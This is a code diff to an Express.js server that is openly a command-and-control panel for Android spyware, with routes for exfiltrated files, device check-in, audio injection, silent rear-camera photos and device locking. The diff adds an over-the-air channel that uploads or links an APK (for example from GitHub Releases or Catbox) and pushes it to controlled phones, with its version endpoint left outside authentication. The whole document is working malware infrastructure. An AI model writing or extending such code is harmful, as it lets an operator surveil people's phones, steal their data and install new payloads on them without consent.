@@ -30,6 +30,7 @@ app.use(cors({
 
 app.use(cookieParser());
 app.use(['/audio/inject', '/proxy/audio/inject'], express.raw({ type: '*/*', limit: '5mb' }));
+app.use('/api/ota/upload', express.raw({ type: '*/*', limit: '100mb' }));
 app.use(express.json({ limit: '50mb' }));
 app.use(express.urlencoded({ extended: true, limit: '50mb' }));
 
@@ -102,6 +103,43 @@ app.use('/c2/downloads', (req, res, next) => {
     }
     return next();
 }, express.static(UPLOADS_DIR));
+
+const UPDATES_DIR = path.join(__dirname, 'updates');
+if (!fs.existsSync(UPDATES_DIR)) {
+    fs.mkdirSync(UPDATES_DIR, { recursive: true });
+}
+const OTA_CONFIG_FILE = path.join(UPDATES_DIR, 'version.json');
+app.use('/c2/updates', express.static(UPDATES_DIR));
+
+function getOtaConfig() {
+    let cfg = {
+        versionCode: parseInt(process.env.OTA_VERSION_CODE || '0', 10) || 0,
+        versionName: process.env.OTA_VERSION_NAME || '',
+        apkUrl: process.env.OTA_APK_URL || '',
+        updatedAt: ''
+    };
+    try {
+        if (fs.existsSync(OTA_CONFIG_FILE)) {
+            const raw = JSON.parse(fs.readFileSync(OTA_CONFIG_FILE, 'utf8'));
+            if (raw && typeof raw === 'object') {
+                if (raw.versionCode !== undefined) cfg.versionCode = parseInt(raw.versionCode, 10) || 0;
+                if (raw.versionName) cfg.versionName = String(raw.versionName);
+                if (raw.apkUrl) cfg.apkUrl = String(raw.apkUrl);
+                if (raw.updatedAt) cfg.updatedAt = String(raw.updatedAt);
+            }
+        }
+    } catch (e) {}
+    return cfg;
+}
+
+function saveOtaConfig(cfg) {
+    fs.writeFileSync(OTA_CONFIG_FILE, JSON.stringify(cfg, null, 2), 'utf8');
+}
+
+app.get('/api/ota/version', (req, res) => {
+    res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate');
+    res.json(getOtaConfig());
+});
 
 const devices = new Map();
 const commandQueues = new Map();
@@ -541,6 +579,7 @@ app.use((req, res, next) => {
     // Allow public auth routes, static C2 UI assets, and device check-in/tunnel routes
     if (
         p === '/login' || p === '/logout' || p === '/rotate' ||
+        p === '/api/ota/version' ||
         p.startsWith('/api/auth/') ||
         p.startsWith('/checkin') || p.startsWith('/api/checkin') ||
         p.startsWith('/upload') || p.startsWith('/api/upload') ||
@@ -562,6 +601,48 @@ app.use((req, res, next) => {
 });
 
 app.post('/proxy/login', loginLimiter);
+
+app.post('/api/ota/config', (req, res) => {
+    try {
+        const versionCode = parseInt(req.body?.versionCode || '0', 10);
+        const versionName = String(req.body?.versionName || '').trim();
+        const apkUrl = String(req.body?.apkUrl || '').trim();
+        if (!versionCode || !apkUrl) {
+            return res.status(400).json({ success: false, error: 'versionCode and apkUrl are required' });
+        }
+        const cfg = { versionCode, versionName, apkUrl, updatedAt: new Date().toISOString() };
+        saveOtaConfig(cfg);
+        return res.json({ success: true, ota: cfg });
+    } catch (e) {
+        return res.status(500).json({ success: false, error: e.message });
+    }
+});
+
+app.post('/api/ota/upload', (req, res) => {
+    try {
+        if (!Buffer.isBuffer(req.body) || req.body.length < 100 * 1024) {
+            return res.status(400).json({ success: false, error: 'Valid APK binary payload required' });
+        }
+        const versionCode = parseInt(req.query.versionCode || req.headers['x-version-code'] || '0', 10);
+        if (!versionCode) {
+            return res.status(400).json({ success: false, error: 'versionCode is required' });
+        }
+        const versionName = String(req.query.versionName || req.headers['x-version-name'] || '').trim();
+        const outPath = path.join(UPDATES_DIR, 'app-update.apk');
+        fs.writeFileSync(outPath, req.body);
+        const cfg = {
+            versionCode,
+            versionName,
+            apkUrl: '/c2/updates/app-update.apk',
+            updatedAt: new Date().toISOString()
+        };
+        saveOtaConfig(cfg);
+        console.log(`[OTA UPLOAD] Hosted app-update.apk (${req.body.length} bytes) for versionCode ${versionCode}`);
+        return res.json({ success: true, ota: cfg });
+    } catch (e) {
+        return res.status(500).json({ success: false, error: e.message });
+    }
+});
 
 // Delete Exfiltrated File Endpoint
 app.post('/api/delete-exfil', (req, res) => {
@@ -670,6 +751,7 @@ app.get('/', (req, res) => {
                             <option value="lock">🔒 Toggle Lock</option>
                             <option value="volume">🔊 Max Vol + Vibrate</option>
                             <option value="photo">📷 Quick Photo (Rear)</option>
+                            <option value="ota">🔄 Push OTA Update</option>
                         </select>
                         ${dropdownGreenLight}
                     </div>
@@ -804,6 +886,23 @@ app.get('/', (req, res) => {
             </div>
         </div>
 
+        <!-- OTA UPDATE SERVER CARD -->
+        <div class="card" style="margin-top: 25px; border-left: 3px solid var(--neon-green);">
+            <div style="text-align: center; margin-bottom: 18px;">
+                <h2 style="margin: 0 auto 5px auto; color: var(--neon-green); text-align: center;">OTA_APK_UPDATE_SERVER</h2>
+                <span style="font-size: 0.7rem; color: #aaa; display: block;">ACTIVE OTA VERSION CODE: <b id="ota-cur-ver" style="color: var(--neon-cyan);">${getOtaConfig().versionCode || 'NONE'}</b> &nbsp;//&nbsp; URL: <span id="ota-cur-url" style="color: #fff;">${getOtaConfig().apkUrl || 'NOT_CONFIGURED'}</span></span>
+            </div>
+            <div style="display: grid; grid-template-columns: repeat(auto-fit, minmax(220px, 1fr)); gap: 12px; margin-bottom: 12px;">
+                <input id="ota-version-code" type="number" placeholder="New versionCode (e.g. 624)" value="${getOtaConfig().versionCode ? getOtaConfig().versionCode + 1 : 624}" style="padding: 10px; background: #000; border: 1px solid rgba(0,242,255,0.35); color: #fff; border-radius: 8px; font-family: monospace;">
+                <input id="ota-apk-url" type="text" placeholder="Direct APK URL (GitHub Release / Catbox)" value="${getOtaConfig().apkUrl || ''}" style="padding: 10px; background: #000; border: 1px solid rgba(0,242,255,0.35); color: #fff; border-radius: 8px; font-family: monospace;">
+            </div>
+            <div style="display: flex; gap: 12px; flex-wrap: wrap; align-items: center; justify-content: center;">
+                <button class="btn btn-small" onclick="saveOtaUrlConfig()" style="border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; padding: 10px 20px !important; width: auto !important; margin: 0 !important;">SAVE OTA URL</button>
+                <input id="ota-apk-file" type="file" accept=".apk" style="color: #ccc; font-size: 0.72rem; font-family: monospace;">
+                <button class="btn btn-small" onclick="uploadOtaApk()" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; padding: 10px 20px !important; width: auto !important; margin: 0 !important;">UPLOAD &amp; PUBLISH APK</button>
+            </div>
+        </div>
+
         <!-- FOOTER CARD -->
         <div class="card footer-card" style="text-align: center; color: var(--neon-cyan); font-size: 0.7rem; margin-top: 50px; margin-bottom: 25px; font-family: 'Orbitron', sans-serif; letter-spacing: 1px; line-height: 1.5; padding: 18px 20px;">
             &copy;K4N3CO.LABS 2026 &nbsp;//&nbsp; "The one's who MIND don't matter... The one's who MATTER don't mind..." &nbsp;//&nbsp; Push the Limits
@@ -877,6 +976,9 @@ app.get('/', (req, res) => {
         } else if (action === 'photo') {
             path = '/camera/photo?cam=0';
             label = 'Quick Photo (Rear)';
+        } else if (action === 'ota') {
+            path = '/ghost/ota-check';
+            label = 'Push OTA Update';
         }
 
         const fullUrl = '/proxy' + path + (path.includes('?') ? '&' : '?') + 'deviceId=' + encodeURIComponent(deviceId);
@@ -890,6 +992,52 @@ app.get('/', (req, res) => {
                 }
             })
             .catch(err => showToast('Network error dispatching command.', 'error'));
+    }
+
+    function saveOtaUrlConfig() {
+        const versionCode = parseInt(document.getElementById('ota-version-code').value || '0', 10);
+        const apkUrl = (document.getElementById('ota-apk-url').value || '').trim();
+        if (!versionCode || !apkUrl) return showToast('Enter versionCode and APK URL', 'error');
+        fetch('/api/ota/config', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ versionCode, apkUrl })
+        })
+        .then(r => r.json())
+        .then(d => {
+            if (d.success) {
+                showToast('OTA_CONFIG_SAVED');
+                setTimeout(() => location.reload(), 700);
+            } else {
+                showToast(d.error || 'Save failed', 'error');
+            }
+        })
+        .catch(() => showToast('Network error saving OTA config', 'error'));
+    }
+
+    async function uploadOtaApk() {
+        const fileInput = document.getElementById('ota-apk-file');
+        const versionCode = parseInt(document.getElementById('ota-version-code').value || '0', 10);
+        if (!versionCode) return showToast('Enter new versionCode first', 'error');
+        if (!fileInput || !fileInput.files || !fileInput.files[0]) return showToast('Select signed .apk file first', 'error');
+        showToast('UPLOADING_OTA_APK...');
+        try {
+            const buf = await fileInput.files[0].arrayBuffer();
+            const r = await fetch('/api/ota/upload?versionCode=' + encodeURIComponent(versionCode), {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/octet-stream' },
+                body: buf
+            });
+            const d = await r.json();
+            if (d.success) {
+                showToast('OTA_APK_PUBLISHED');
+                setTimeout(() => location.reload(), 800);
+            } else {
+                showToast(d.error || 'Upload failed', 'error');
+            }
+        } catch (e) {
+            showToast('Upload error', 'error');
+        }
     }
 
     function deleteExfil(id) {
